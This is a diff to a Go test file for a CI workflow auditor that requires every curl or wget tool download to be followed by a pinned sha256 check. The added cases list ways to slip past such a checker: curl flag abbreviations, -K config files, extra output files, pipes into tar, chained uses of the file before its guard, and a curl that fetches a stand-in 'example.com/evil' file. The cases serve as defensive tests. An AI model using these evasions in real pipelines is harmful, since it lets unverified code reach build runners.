@@ -1,6 +1,7 @@
 package check_test
 
 import (
+	"fmt"
 	"os"
 	"path/filepath"
 	"regexp"
@@ -1602,29 +1603,72 @@ func auditWithoutFinding(branch string) string {
 }
 
 // auditChecksum is one tool download of a download step: the job it runs in,
-// the name its error gives it, the env: variable that holds its pin and the file
-// the step writes the download to, which is the file it checksums.
+// the name its error gives it, the env: variable that holds its pin, the shell
+// variable the step writes it under and the file the step writes the download
+// to, which is the file it checksums.
 type auditChecksum struct {
-	job, tool, variable, file string
+	job, tool, variable, dir, file string
+	// step is the name of the step that downloads it: the same file, age.tar.gz,
+	// is downloaded in three jobs, so a message that names the file alone says
+	// nothing of where the download is (issue #941).
+	step string
 }
 
 // auditChecksums are the accepted fixture's tool downloads, in the order the
-// steps run them: the checks job's five, the model job's three and the publish
-// job's one. Each download is one guard of its own, so a case per download is
+// steps run them: the checks job's eight, the model job's three and the publish
+// job's two. Each download is one guard of its own, so a case per download is
 // what holds every one of them: a step whose guard is required once would still
 // accept a download left bare. The two artifacts' zips are no tool pin: their
 // digest comes from artifact.json, the check's own output, and zipDigest holds
-// that check.
+// that check. The list is no hand list the check itself reads (issue #941): it is
+// what the cases below mutate, one download at a time.
 var auditChecksums = []auditChecksum{
-	{"checks", "gitleaks", "GITLEAKS_SHA256", "gitleaks.tar.gz"},
-	{"checks", "osv-scanner", "OSV_SCANNER_SHA256", "osv-scanner"},
-	{"checks", "zizmor", "ZIZMOR_SHA256", "zizmor.tar.gz"},
-	{"checks", "actionlint", "ACTIONLINT_SHA256", "actionlint.tar.gz"},
-	{"checks", "age", "AGE_SHA256", "age.tar.gz"},
-	{"model", "bubblewrap", "BUBBLEWRAP_DEB_SHA256", "bubblewrap.deb"},
-	{"model", "socat", "SOCAT_DEB_SHA256", "socat.deb"},
-	{"model", "age", "AGE_SHA256", "age.tar.gz"},
-	{"publish", "gitleaks", "GITLEAKS_SHA256", "gitleaks.tar.gz"},
+	auditDownloadGitleaks, auditDownloadOsvScanner, auditDownloadZizmor, auditDownloadActionlint,
+	auditDownloadChecksAge, auditDownloadScorecard, auditDownloadCosign, auditDownloadTrivy,
+	auditDownloadBubblewrap, auditDownloadSocat, auditDownloadModelAge,
+	auditDownloadPublishGitleaks, auditDownloadPublishAge,
+}
+
+// auditDownloadToolsStep is the checks and publish jobs' download step, and
+// auditDownloadInstallStep the model job's: the steps the downloads are in.
+const (
+	auditDownloadToolsStep   = "Download the pinned tools and verify their checksums"
+	auditDownloadInstallStep = "Install the pinned tools"
+)
+
+// The accepted fixture's downloads, one per curl in its steps: each one's file,
+// the env: variable that holds its pin, the shell variable the step writes it
+// under and the step it is in. The publish job's age is the one download under a
+// variable of its own, ${dl}: a download's file is named the way its step names
+// it, and a guard naming another file is no guard of it (issue #941).
+var (
+	auditDownloadGitleaks        = auditChecksum{"checks", "gitleaks", "GITLEAKS_SHA256", "${RUNNER_TEMP}", "gitleaks.tar.gz", auditDownloadToolsStep}
+	auditDownloadOsvScanner      = auditChecksum{"checks", "osv-scanner", "OSV_SCANNER_SHA256", "${RUNNER_TEMP}", "osv-scanner", auditDownloadToolsStep}
+	auditDownloadZizmor          = auditChecksum{"checks", "zizmor", "ZIZMOR_SHA256", "${RUNNER_TEMP}", "zizmor.tar.gz", auditDownloadToolsStep}
+	auditDownloadActionlint      = auditChecksum{"checks", "actionlint", "ACTIONLINT_SHA256", "${RUNNER_TEMP}", "actionlint.tar.gz", auditDownloadToolsStep}
+	auditDownloadChecksAge       = auditChecksum{"checks", "age", "AGE_SHA256", "${RUNNER_TEMP}", "age.tar.gz", auditDownloadToolsStep}
+	auditDownloadScorecard       = auditChecksum{"checks", "scorecard", "SCORECARD_SHA256", "${RUNNER_TEMP}", "scorecard.tar.gz", auditDownloadToolsStep}
+	auditDownloadCosign          = auditChecksum{"checks", "cosign", "COSIGN_SHA256", "${RUNNER_TEMP}", "cosign", auditDownloadToolsStep}
+	auditDownloadTrivy           = auditChecksum{"checks", "trivy", "TRIVY_SHA256", "${RUNNER_TEMP}", "trivy.tar.gz", auditDownloadToolsStep}
+	auditDownloadBubblewrap      = auditChecksum{"model", "bubblewrap", "BUBBLEWRAP_DEB_SHA256", "${RUNNER_TEMP}", "bubblewrap.deb", auditDownloadInstallStep}
+	auditDownloadSocat           = auditChecksum{"model", "socat", "SOCAT_DEB_SHA256", "${RUNNER_TEMP}", "socat.deb", auditDownloadInstallStep}
+	auditDownloadModelAge        = auditChecksum{"model", "age", "AGE_SHA256", "${RUNNER_TEMP}", "age.tar.gz", auditDownloadInstallStep}
+	auditDownloadPublishGitleaks = auditChecksum{"publish", "gitleaks", "GITLEAKS_SHA256", "${RUNNER_TEMP}", "gitleaks.tar.gz", auditDownloadToolsStep}
+	auditDownloadPublishAge      = auditChecksum{"publish", "age", "AGE_SHA256", "${dl}", "age.tar.gz", auditDownloadToolsStep}
+)
+
+// auditChecksumFile returns the file download d writes and checks, as the step
+// names it: the message a case expects names that same text.
+func auditChecksumFile(d auditChecksum) string {
+	return d.dir + "/" + d.file
+}
+
+// auditStepLabel returns where download d is, as a message names it, without
+// the step's line: the job and the step's name. A message holds the step's line
+// between that label and its rule's text, so a case names the two apart, and a
+// message that names the file alone fails it (issue #941).
+func auditStepLabel(d auditChecksum) string {
+	return "jobs: " + d.job + ": step \"" + d.step + "\""
 }
 
 // auditChecksumGuard returns download d's checksum check as the accepted fixture
@@ -1648,7 +1692,7 @@ func auditChecksumBare(d auditChecksum) string {
 // auditChecksumCheck is the comparison both forms are built from: the pin the
 // step's env: holds, the file the step downloaded, and sha256sum --check.
 func auditChecksumCheck(d auditChecksum) string {
-	return "echo \"${" + d.variable + "}  ${RUNNER_TEMP}/" + d.file + "\" | sha256sum --check --strict -"
+	return "echo \"${" + d.variable + "}  " + auditChecksumFile(d) + "\" | sha256sum --check --strict -"
 }
 
 // checksumsOf returns the downloads of the job's steps, in the order the steps
@@ -1695,6 +1739,251 @@ var auditChecksumBreakages = []struct {
 		return joinedBranch(auditChecksumGuard(d))
 	}},
 }
+
+// auditDownloadUses are the accepted shape's downloads whose line that uses the
+// file a guard checks is a line of its own in one place, with that line: the tar
+// that unpacks the download, the dpkg that installs the deb and the install that
+// puts the binary on PATH (issue #941). A guard moved below its own use refuses
+// nothing the step then unpacks, installs or runs, so the file reaches the
+// runner's PATH whether or not it matches its pin. The two gitleaks downloads are
+// no row here: the checks and publish jobs' tar lines are one text.
+var auditDownloadUses = []struct {
+	download auditChecksum
+	use      string
+}{
+	{auditDownloadOsvScanner, `install -m 0755 "${RUNNER_TEMP}/osv-scanner" "${bin}/osv-scanner"`},
+	{auditDownloadZizmor, `tar -C "${bin}" -xzf "${RUNNER_TEMP}/zizmor.tar.gz" zizmor`},
+	{auditDownloadActionlint, `tar -C "${bin}" -xzf "${RUNNER_TEMP}/actionlint.tar.gz" actionlint`},
+	{auditDownloadChecksAge, `tar -C "${RUNNER_TEMP}" -xzf "${RUNNER_TEMP}/age.tar.gz"`},
+	{auditDownloadScorecard, `tar -C "${bin}" -xzf "${RUNNER_TEMP}/scorecard.tar.gz" scorecard`},
+	{auditDownloadCosign, `install -m 0755 "${RUNNER_TEMP}/cosign" "${bin}/cosign"`},
+	{auditDownloadTrivy, `tar -C "${bin}" -xzf "${RUNNER_TEMP}/trivy.tar.gz" trivy`},
+	{auditDownloadBubblewrap, `sudo dpkg -i "${RUNNER_TEMP}/bubblewrap.deb"`},
+	{auditDownloadSocat, `sudo dpkg -i "${RUNNER_TEMP}/socat.deb"`},
+	{auditDownloadModelAge, `tar -C "${RUNNER_TEMP}/downloads" -xzf "${RUNNER_TEMP}/age.tar.gz" age/age`},
+	{auditDownloadPublishAge, `tar -C "${dl}" -xzf "${dl}/age.tar.gz" age/age`},
+}
+
+// auditDownloadWrongFiles are the guards that name another file than the curl
+// they follow wrote: the copy of a neighbour's check in a download's place, and a
+// file no curl of the step writes at all. Neither is a guard of the download,
+// whatever pin it compares (issue #941).
+var auditDownloadWrongFiles = []struct {
+	name     string
+	download auditChecksum
+	check    string
+}{
+	{
+		name:     "the checks job's scorecard guard naming trivy's file and pin",
+		download: auditDownloadScorecard,
+		check:    auditChecksumCheck(auditDownloadTrivy),
+	},
+	{
+		name:     "the checks job's cosign guard naming a file no curl of the step writes",
+		download: auditDownloadCosign,
+		check:    "echo \"${COSIGN_SHA256}  ${RUNNER_TEMP}/cosign-linux-amd64\" | sha256sum --check --strict -",
+	},
+}
+
+// auditGuardAfterUse returns doc with download d's guard taken out of its place
+// and put back below use, the line that uses the file the guard checks.
+func auditGuardAfterUse(t *testing.T, doc string, d auditChecksum, use string) string {
+	t.Helper()
+
+	doc = mutate(t, doc, auditChecksumGuard(d), "")
+
+	return mutate(t, doc, use+"\n", use+"\n"+auditChecksumGuard(d))
+}
+
+// auditPublishAgeURL is the release URL the publish job's age download reads:
+// the cases that rewrite that download's flags keep it.
+const auditPublishAgeURL = "https://github.com/FiloSottile/age/releases/download/${AGE_VERSION}/age-${AGE_VERSION#v}-linux-amd64.tar.gz"
+
+// auditPublishAgeCurl is the publish job's age download as the accepted shape
+// writes it: the browser of those cases, since its step's spec names no tool, so
+// no hand-listed rule holds it and the derived rule is the only one that does.
+const auditPublishAgeCurl = `          curl -fsSLo "${dl}/age.tar.gz" "` + auditPublishAgeURL + `"`
+
+// auditUnreadableDownloads are the downloads the check cannot read, written in
+// the publish job's age curl's place: an output file no double quotes make, a
+// redirect of curl's output, a pipe after it, curl's own -O and --remote-name,
+// and wget. Each is a download, so a check that reads the curls it understands
+// and passes over the rest holds none of these to a pin (issue #941's review, A).
+var auditUnreadableDownloads = []struct{ name, line string }{
+	{"an unquoted -o", `          curl -fsSL -o ${dl}/x "` + auditPublishAgeURL + `"`},
+	{"a single-quoted -o", `          curl -fsSL -o '${dl}/x' "` + auditPublishAgeURL + `"`},
+	{"a redirect of its output", `          curl -fsSL "` + auditPublishAgeURL + `" > "${dl}/x"`},
+	{"a pipe after it", `          curl -fsSL "` + auditPublishAgeURL + `" | tar -xz -C "${bin}"`},
+	{"curl's -O in a short-flag group", `          curl -fsSLO "` + auditPublishAgeURL + `"`},
+	{"curl's --remote-name", `          curl --remote-name "` + auditPublishAgeURL + `"`},
+	{"wget instead of curl", `          wget -O "${dl}/x" "` + auditPublishAgeURL + `"`},
+	// A curl that also writes a file by name is a download whose file the reader
+	// cannot name: curl writes the URL's last segment for -O, --remote-name and
+	// --remote-name-all, -: and --next start a second transfer whose flags the
+	// reader would read as this one's, and a second file by name leaves the guard
+	// of one of them held by the other (review round 3, B4).
+	{"an -o and curl's -O", `          curl -fsSLo "${dl}/age.tar.gz" -O "` + auditPublishAgeURL + `"`},
+	{"an --output and curl's --remote-name", `          curl -fsSL --output "${dl}/age.tar.gz" --remote-name "` + auditPublishAgeURL + `"`},
+	{"an -o and curl's --remote-name-all", `          curl -fsSLo "${dl}/age.tar.gz" --remote-name-all "` + auditPublishAgeURL + `"`},
+	{"an -o and curl's --next", `          curl -fsSLo "${dl}/age.tar.gz" --next "` + auditPublishAgeURL + `"`},
+	{"an -o and curl's -:", `          curl -fsSLo "${dl}/age.tar.gz" -: "` + auditPublishAgeURL + `"`},
+	// curl accepts any unambiguous prefix of a long option, so the flags below are
+	// the ones the accepted shape refuses past their first letters: --remote-nam
+	// and --remote-name-al name the URL's last segment, --nex starts a second
+	// transfer, and --output-dir moves where -o writes (review round 4, A5).
+	{"an --remote-nam beside the -o", `          curl -fsSLo "${dl}/age.tar.gz" --remote-nam "` + auditPublishAgeURL + `"`},
+	{"an --remote-name-al beside the -o", `          curl -fsSLo "${dl}/age.tar.gz" --remote-name-al "` + auditPublishAgeURL + `"`},
+	{"an --nex beside the -o", `          curl -fsSLo "${dl}/age.tar.gz" --nex "` + auditPublishAgeURL + `"`},
+	{"an --output-dir beside the -o", `          curl -fsSLo "${dl}/age.tar.gz" --output-dir "${dl}/sub" "` + auditPublishAgeURL + `"`},
+	// Two output flags in one curl command write two files, so the file the guard
+	// below names is one of them and the other is held by no guard at all: the
+	// command is one the reader cannot read, whatever the spelling of the values
+	// (review round 4, A1).
+	{"two -o flags, the guarded file last", auditTwoOutputsAgeCurl},
+	{"two -o flags, the first unquoted", auditUnquotedFirstOutputAgeCurl},
+	// A -O after a $( ) of the curl's own is the curl's -O: the substitution is a
+	// command inside the one the curl runs, and its ) ends no command (review
+	// round 4, A3).
+	{"a -O after a $( ) of its own", `          curl -fsSLo "${dl}/age.tar.gz" "` + auditPublishAgeURL + `" "$(basename x)" -O`},
+	// A substitution opens where the shell opens one: a \$ inside double quotes is
+	// a literal $, so the ( after it opens nothing and the -O after it is the
+	// curl's own, and a $( that never closes leaves a command the reader cannot
+	// follow to its end (review round 5, A1).
+	{"a $( that a backslash escapes", `          curl -fsSL -o "${dl}/age.tar.gz" "\$(" -O "` + auditPublishAgeURL + `"`},
+	{"a $( that never closes", `          curl -fsSLo "${dl}/age.tar.gz" "$(cat u"`},
+	// --expand-output writes a second file beside the -o's, and -K, --config and
+	// its abbreviations read flags from a file: each is an output or an option the
+	// reader cannot see, so neither the file nor the guard is the download's
+	// (review round 5, A2).
+	{"an -o and curl's --expand-output", `          curl -fsSLo "${dl}/age.tar.gz" --expand-output "${dl}/x" "` + auditPublishAgeURL + `"`},
+	{"a -K that reads an options file", `          curl -fsSLo "${dl}/age.tar.gz" -K "${dl}/cfg" "` + auditPublishAgeURL + `"`},
+	{"a --config that reads an options file", `          curl -fsSLo "${dl}/age.tar.gz" --config "${dl}/cfg" "` + auditPublishAgeURL + `"`},
+	{"a --con that reads an options file", `          curl -fsSLo "${dl}/age.tar.gz" --con "${dl}/cfg" "` + auditPublishAgeURL + `"`},
+	// --expa is as short as --expand-output gets refused, and -K and -O join the
+	// flags of a short-flag group as well as standing alone: curl bundles -K into
+	// -sK, and -O and -K into groups that hold a digit (-0O) or a # (-#K), which
+	// it reads as -0 and -# beside them (review round 6, A).
+	{"a --expa for --expand-output", `          curl -fsSLo "${dl}/age.tar.gz" --expa "${dl}/cfg" "` + auditPublishAgeURL + `"`},
+	{"a -K in a short-flag group", `          curl -fsSLo "${dl}/age.tar.gz" -sK "${dl}/cfg" "` + auditPublishAgeURL + `"`},
+	{"curl's -O in a short-flag group that holds a digit", `          curl -fsSLo "${dl}/age.tar.gz" -0O "` + auditPublishAgeURL + `"`},
+	{"a -K in a short-flag group that holds a #", `          curl -fsSLo "${dl}/age.tar.gz" -#K "${dl}/cfg" "` + auditPublishAgeURL + `"`},
+}
+
+// auditTwoOutputsAgeCurl and auditUnquotedFirstOutputAgeCurl are one curl
+// command that writes two files by two -o flags, the guarded ${dl}/age.tar.gz
+// second: the reader reads one output file per curl, so it reads neither of
+// these, and the first writes its second value unquoted as well (review round 4,
+// A1).
+const (
+	auditTwoOutputsAgeCurl          = `          curl -fsSL -o "${dl}/evil" "https://example.com/evil" -o "${dl}/age.tar.gz" "` + auditPublishAgeURL + `"`
+	auditUnquotedFirstOutputAgeCurl = `          curl -fsSL -o evil "https://example.com/evil" -o "${dl}/age.tar.gz" "` + auditPublishAgeURL + `"`
+)
+
+// auditWrappedAgeCurl is the publish job's age curl with its flags split across
+// \ continuations: one command to the shell, so one download, and the same file
+// the check must read (issue #941's review, B).
+const auditWrappedAgeCurl = "          curl -fsSLo \\\n" +
+	"            \"${dl}/age.tar.gz\" \\\n" +
+	"            \"" + auditPublishAgeURL + "\""
+
+// auditLongOutputAgeCurl and auditLongOutputEqualsAgeCurl write the same file by
+// --output, with the value after a space and after =: the two forms the check
+// must read as a download (issue #941's review, F).
+const (
+	auditLongOutputAgeCurl       = `          curl -fsSL --output "${dl}/age.tar.gz" "` + auditPublishAgeURL + `"`
+	auditLongOutputEqualsAgeCurl = `          curl -fsSL --output="${dl}/age.tar.gz" "` + auditPublishAgeURL + `"`
+)
+
+// auditHeaderAgeCurl is the same download with a header that holds -o: the flag
+// inside the header's value is no output file, and the -o after it is the one
+// that writes the file (issue #941's review, E).
+const auditHeaderAgeCurl = `          curl -fsSL -H "X-y: -o" -o "${dl}/age.tar.gz" "` + auditPublishAgeURL + `"`
+
+// auditNestedAgeGuard is the publish job's age guard inside a block of its own,
+// one line below the curl: the guard must be the next command line after the
+// curl, at the curl's own indentation, so a guard of an enclosing block holds no
+// download (issue #941's review, C).
+const auditNestedAgeGuard = "          if [ -z \"${SKIP:-}\" ]; then\n" +
+	"            if ! echo \"${AGE_SHA256}  ${dl}/age.tar.gz\" | sha256sum --check --strict -; then\n" +
+	"              echo \"::error title=Audit publish::age's checksum differs from its pin: see runbook step 11\"\n" +
+	"              exit 1\n" +
+	"            fi\n" +
+	"          fi\n"
+
+// auditAgeUseLine is the publish job's line that unpacks the age download the
+// accepted shape writes, and auditAgeUseByName is that use spelt from the
+// download's directory, so the line names age.tar.gz and not ${dl}/age.tar.gz:
+// a guard below it is not the curl's next line, whatever the tar wrote (issue
+// #941's review, C).
+const (
+	auditAgeUseLine     = `          tar -C "${dl}" -xzf "${dl}/age.tar.gz" age/age`
+	auditAgeUseByName   = "          cd \"${dl}\"\n          tar -xzf age.tar.gz\n"
+	auditPublishAgeFile = "${dl}/age.tar.gz"
+)
+
+// auditAgeCurlInBlock is the publish job's age curl inside an enclosing if, at
+// the curl's own indentation below it, with the guard after the enclosing block's
+// fi: the curl is one block in from the guard, which is the shallower direction
+// of the same fault as auditNestedAgeGuard (review round 3, B1).
+const auditAgeCurlInBlock = "          if [ -n \"${SKIP:-}\" ]; then\n" +
+	"  " + auditPublishAgeCurl + "\n" +
+	"          fi"
+
+// auditQuotedDownloadNames are two lines that name a curl and a wget inside a
+// quoted value, after the guarded download: no command runs either, so the
+// derived rule holds no download of them (review round 3, B2).
+const auditQuotedDownloadNames = "          echo \"::error title=Audit publish::no curl -fsSLo \\\"${dl}/ghost.tar.gz\\\" and no wget -O \\\"${dl}/ghost.tar.gz\\\" in this step: see runbook step 11\""
+
+// auditTwoDownloadsAgeLine are two downloads on one logical line: a second curl
+// after a ; and a curl followed by a wget. The reader reads one output flag of
+// one curl per line, so a line that runs two downloads is one it cannot read
+// (review round 3, B3).
+const (
+	auditTwoDownloadsAgeLine   = `          curl -fsSLo "${dl}/age.tar.gz" "` + auditPublishAgeURL + `"; curl -fsSLo "${dl}/ghost.tar.gz" "` + auditPublishAgeURL + `"`
+	auditCurlThenWgetAgeLine   = `          curl -fsSLo "${dl}/age.tar.gz" "` + auditPublishAgeURL + `" && wget -O "${dl}/ghost.tar.gz" "` + auditPublishAgeURL + `"`
+	auditBacktickAgeCurl       = "          x=`curl -fsSLo \"${dl}/age.tar.gz\" \"" + auditPublishAgeURL + "\"`"
+	auditAnsiCAgeCurl          = `          x=$'\'' curl -fsSLo "${dl}/age.tar.gz" "` + auditPublishAgeURL + `"`
+	auditChainedInstallAgeCurl = `          curl -fsSLo "${dl}/age.tar.gz" "` + auditPublishAgeURL + `" && sudo install -o root "${dl}/age.tar.gz" "${bin}/age"`
+	auditChainedTarAgeCurl     = `          curl -fsSLo "${dl}/age.tar.gz" "` + auditPublishAgeURL + `" && tar -o "${dl}/z" -xf "${dl}/age.tar.gz"`
+)
+
+// auditAbsoluteAgeCurl is the publish job's age curl written by its absolute
+// path: the reader reads curl by the word the shell would run, so the download
+// is the one the derived rule holds, with or without its guard (review round 3,
+// B5).
+const auditAbsoluteAgeCurl = `          /usr/bin/curl -fsSLo "${dl}/age.tar.gz" "` + auditPublishAgeURL + `"`
+
+// auditChainedAgeCurls are the publish job's age curl with a second command
+// chained onto its own logical line: that command runs after the curl and
+// before the guard on the next line, whatever it writes and however it spells
+// the file - a use of the download is no use of a spelling, and the guard's
+// place is what keeps the file from being read before its pin is checked (review
+// round 4, A2).
+var auditChainedAgeCurls = []struct{ name, line string }{
+	{"a tar that names the file from $dl", `          curl -fsSLo "${dl}/age.tar.gz" "` + auditPublishAgeURL + `" && tar -xzf "$dl/age.tar.gz" -C "$bin"`},
+	{"a tar that names another variable", `          curl -fsSLo "${dl}/age.tar.gz" "` + auditPublishAgeURL + `" && tar -xf "$f"`},
+	{"a subshell that unpacks the file in its own directory", `          curl -fsSLo "${dl}/age.tar.gz" "` + auditPublishAgeURL + `" && (cd "${dl}" && tar -xzf age.tar.gz)`},
+	// This chain only names a file beside the download, and it is still a use: the
+	// rule reads the chain, not what each command spells, so the guard below it is
+	// as late as one below a tar of the same file (review round 4, A2).
+	{"an echo that names a file beside the download", `          curl -fsSLo "${dl}/age.tar.gz" "` + auditPublishAgeURL + `" && echo "${dl}/age.tar.gz.bak"`},
+}
+
+// auditSubstitutionAgeCurl is the publish job's age download with its URL as a
+// $( ) inside double quotes: the substitution is a command of the curl's own,
+// and the ) that ends it ends no part of the curl, so the -o after it is the
+// curl's output flag and the guard below the curl checks the file it wrote
+// (review round 4, A3).
+const auditSubstitutionAgeCurl = `          curl -fsSL "$(cat u)" -o "${dl}/age.tar.gz" "` + auditPublishAgeURL + `"`
+
+// auditEscapedAgeCurl and auditBacktickEscapedAgeCurl are the publish job's age
+// curl written with an escaped command word, \curl: the shell runs curl, so the
+// download is the one the guard below must hold, and a line that also holds a
+// backtick is one the reader cannot follow (review round 4, A4).
+const (
+	auditEscapedAgeCurl         = `          \curl -fsSLo "${dl}/age.tar.gz" "` + auditPublishAgeURL + `"`
+	auditBacktickEscapedAgeCurl = "          x=`\\curl -fsSLo \"${dl}/age.tar.gz\" \"" + auditPublishAgeURL + "\"`"
+)
 
 // Issue #944's anchors: the checks job reads go.mod's Go once, puts the toolchain
 // that go line fetched first on PATH and switches nothing after it, then holds
@@ -1782,6 +2071,10 @@ type auditWorkflowCase struct {
 	// a rule that names the place an entry stands may spell it two ways, and a
 	// case pins the one its line is in.
 	wantNot []string
+	// wantNone are the words no message the case draws may hold: a rule that reads
+	// one download's file must not demand a guard for a file another command only
+	// names after it (review round 3, B8).
+	wantNone []string
 }
 
 // TestAuditWorkflowAcceptsTheAcceptedShape pins that the accepted fixture draws
@@ -1805,6 +2098,87 @@ func auditWorkflowFixtureBytes(t *testing.T) []byte {
 	}
 
 	return src
+}
+
+// auditCurlDownloadPattern matches a curl download as the check reads one: curl
+// as the word a command starts with, also by an absolute path, under sudo and
+// escaped (\curl), with an output flag whose value is double-quoted, -o, -o=,
+// --output or --output=. The fixture is joined over its \ continuations and
+// stripped of its comment lines first, so the pattern counts what the reader
+// reads and no line a pull request commented out (issue #941's review, G; review
+// round 3, B9; review round 5, A3).
+var auditCurlDownloadPattern = regexp.MustCompile(`(?:^|[\s;&|(\\])(?:sudo[ \t]+)?(?:[^\s;&|()]*/)?curl[ \t][^\n]*(?:-[A-Za-z]*o|--output)=?[ \t]*"`)
+
+// auditReadableScript returns doc with every \ continuation joined onto the line
+// it continues and every whole comment line dropped: the text the reader reads a
+// curl from, so the count of downloads is the count of guards it must find
+// (review round 3, B9).
+func auditReadableScript(doc string) string {
+	var out []string
+
+	cur := ""
+
+	for _, line := range strings.Split(doc, "\n") {
+		if body, ok := strings.CutSuffix(line, `\`); ok {
+			cur += body + " "
+
+			continue
+		}
+
+		out = append(out, cur+line)
+		cur = ""
+	}
+
+	if cur != "" {
+		out = append(out, cur)
+	}
+
+	kept := out[:0]
+
+	for _, line := range out {
+		if !strings.HasPrefix(strings.TrimSpace(line), "#") {
+			kept = append(kept, line)
+		}
+	}
+
+	return strings.Join(kept, "\n")
+}
+
+// TestAuditWorkflowChecksumsCoverEveryCurl pins that auditChecksums names every
+// curl download of the accepted shape, one entry each: the cases that remove a
+// download's guard are drawn from that list, so a download the list leaves out
+// has no case of its own and could be left unguarded without a test failing
+// (issue #941's review, G). The fixture is counted, not the list, so a download
+// added to the shape fails here until its author adds the entry and its case.
+func TestAuditWorkflowChecksumsCoverEveryCurl(t *testing.T) {
+	t.Parallel()
+
+	fixture := auditReadableScript(string(auditWorkflowFixtureBytes(t)))
+	if got := len(auditCurlDownloadPattern.FindAllStringIndex(fixture, -1)); got != len(auditChecksums) {
+		t.Fatalf("%s holds %d curls that write a file, and auditChecksums names %d downloads: add an entry to auditChecksums, and with it the case TestAuditWorkflow draws from it, for every curl download the shape gains, so no download goes without a case that leaves it bare (issue #941)",
+			auditWorkflowFixture, got, len(auditChecksums))
+	}
+
+	// The pattern counts the forms the reader reads, so a download written in one
+	// of them is no download the count leaves out (review round 3, B9).
+	for _, form := range []struct{ name, doc string }{
+		{"a short-flag group that ends in o", `curl -fsSLo "${dl}/x" "https://example.com/x"`},
+		{"-o after =", `curl -o="${dl}/x" "https://example.com/x"`},
+		{"--output after a space", `curl --output "${dl}/x" "https://example.com/x"`},
+		{"--output after =", `curl --output="${dl}/x" "https://example.com/x"`},
+		{"a sudo curl", `sudo curl -fsSLo "${dl}/x" "https://example.com/x"`},
+		{"an absolute path", `/usr/bin/curl -fsSLo "${dl}/x" "https://example.com/x"`},
+		{"an escaped command word", `\curl -fsSLo "${dl}/x" "https://example.com/x"`},
+		{"flags on \\ continuations", "curl -fsSLo \\\n  \"${dl}/x\" \\\n  \"https://example.com/x\""},
+	} {
+		t.Run("the pattern counts a download written with "+form.name, func(t *testing.T) {
+			t.Parallel()
+
+			if got := len(auditCurlDownloadPattern.FindAllStringIndex(auditReadableScript(form.doc), -1)); got != 1 {
+				t.Errorf("auditCurlDownloadPattern counts %d downloads in %q, want 1: the pattern reads the forms the check reads, so the fixture's count is the guards the shape must hold (issue #941's review, G)", got, form.doc)
+			}
+		})
+	}
 }
 
 // joinedBranch returns guard, a guard's whole header and branch, with the
@@ -4973,11 +5347,251 @@ func TestAuditWorkflow(t *testing.T) {
 		})
 	}
 
+	// Every curl in a step is a guarded download, whatever tool it fetches
+	// (issue #941): the check derives the workflow's downloads from the curls
+	// themselves, so no hand list of tool names leaves a later one's guard held by
+	// no rule. A download the step then unpacks, installs or runs is the release
+	// its pin covers only while the guard sits on the next command line after the
+	// curl, at the curl's own indentation, and names that same file. Each case
+	// changes one download of the accepted shape and must draw a message naming the
+	// file the curl wrote and the step it is in (issue #941's review, D).
+	for _, download := range auditChecksums {
+		tests = append(tests, auditWorkflowCase{
+			name:     "the " + download.job + " job's " + download.tool + " download with no checksum guard at all",
+			workflow: mutate(t, acceptedWorkflow, auditChecksumGuard(download), ""),
+			wantAll:  []string{auditStepLabel(download), "downloads " + auditChecksumFile(download) + " and checks it against no pin"},
+		})
+	}
+
+	for _, use := range auditDownloadUses {
+		tests = append(tests, auditWorkflowCase{
+			name:     "the " + use.download.job + " job's " + use.download.tool + " guard moved below the line that uses the file",
+			workflow: auditGuardAfterUse(t, acceptedWorkflow, use.download, use.use),
+			wantAll:  []string{auditStepLabel(use.download), "checks the checksum of " + auditChecksumFile(use.download) + " after the step uses it"},
+		})
+	}
+
+	for _, wrong := range auditDownloadWrongFiles {
+		tests = append(tests, auditWorkflowCase{
+			name:     wrong.name,
+			workflow: mutate(t, acceptedWorkflow, auditChecksumCheck(wrong.download), wrong.check),
+			wantAll:  []string{auditStepLabel(wrong.download), "downloads " + auditChecksumFile(wrong.download) + " and checks it against no pin"},
+		})
+	}
+
+	// A download the check cannot read is refused, not passed over (issue
+	// #941's review, A): every way the publish job's age download can write its
+	// file but by a quoted -o or --output, and a download tool other than curl.
+	for _, unreadable := range auditUnreadableDownloads {
+		tests = append(tests, auditWorkflowCase{
+			name:     "the publish job's age download written with " + unreadable.name,
+			workflow: mutate(t, acceptedWorkflow, auditPublishAgeCurl, unreadable.line),
+			wantAll:  []string{auditStepLabel(auditDownloadPublishAge), "runs a download the check cannot read"},
+		})
+	}
+
+	// A \ continuation is one command, so a curl whose flags sit on the lines
+	// after its own is read as the download it is, and held to its guard like any
+	// other (issue #941's review, B).
+	tests = append(tests,
+		auditWorkflowCase{
+			name:     "the publish job's age download with its flags on continuation lines, and its guard",
+			workflow: mutate(t, acceptedWorkflow, auditPublishAgeCurl, auditWrappedAgeCurl),
+		},
+		auditWorkflowCase{
+			name: "the publish job's age download with its flags on continuation lines, and no guard",
+			workflow: mutate(t, mutate(t, acceptedWorkflow, auditPublishAgeCurl, auditWrappedAgeCurl),
+				auditChecksumGuard(auditDownloadPublishAge), ""),
+			wantAll: []string{auditStepLabel(auditDownloadPublishAge), "downloads " + auditPublishAgeFile + " and checks it against no pin"},
+		},
+	)
+
+	// The guard must be the next command line after the curl, at the curl's own
+	// indentation (issue #941's review, C): a guard in a block of its own holds
+	// nothing of the curl's, and one below a use spelt from the download's own
+	// directory is the guard's line too late, whatever that use wrote.
+	tests = append(tests,
+		auditWorkflowCase{
+			name:     "the publish job's age guard in a block of its own below the curl",
+			workflow: mutate(t, acceptedWorkflow, auditChecksumGuard(auditDownloadPublishAge), auditNestedAgeGuard),
+			wantAll:  []string{auditStepLabel(auditDownloadPublishAge), "checks the checksum of " + auditPublishAgeFile + " in another block"},
+		},
+		auditWorkflowCase{
+			name: "the publish job's age guard below a use spelt from the download's directory",
+			workflow: mutate(t, mutate(t, acceptedWorkflow, auditChecksumGuard(auditDownloadPublishAge), ""),
+				auditAgeUseLine+"\n", auditAgeUseByName+auditChecksumGuard(auditDownloadPublishAge)),
+			wantAll: []string{auditStepLabel(auditDownloadPublishAge), "checks the checksum of " + auditPublishAgeFile + " after the step uses it"},
+		},
+	)
+
+	// The output file is the one a quoted -o or --output writes: the -o inside a
+	// header's value is no output file, and --output reads its value after a space
+	// and after = alike (issue #941's review, E and F).
+	tests = append(tests,
+		auditWorkflowCase{
+			name:     "the publish job's age download with a header that holds -o, and its guard",
+			workflow: mutate(t, acceptedWorkflow, auditPublishAgeCurl, auditHeaderAgeCurl),
+		},
+		auditWorkflowCase{
+			name:     "the publish job's age download by --output after a space, and its guard",
+			workflow: mutate(t, acceptedWorkflow, auditPublishAgeCurl, auditLongOutputAgeCurl),
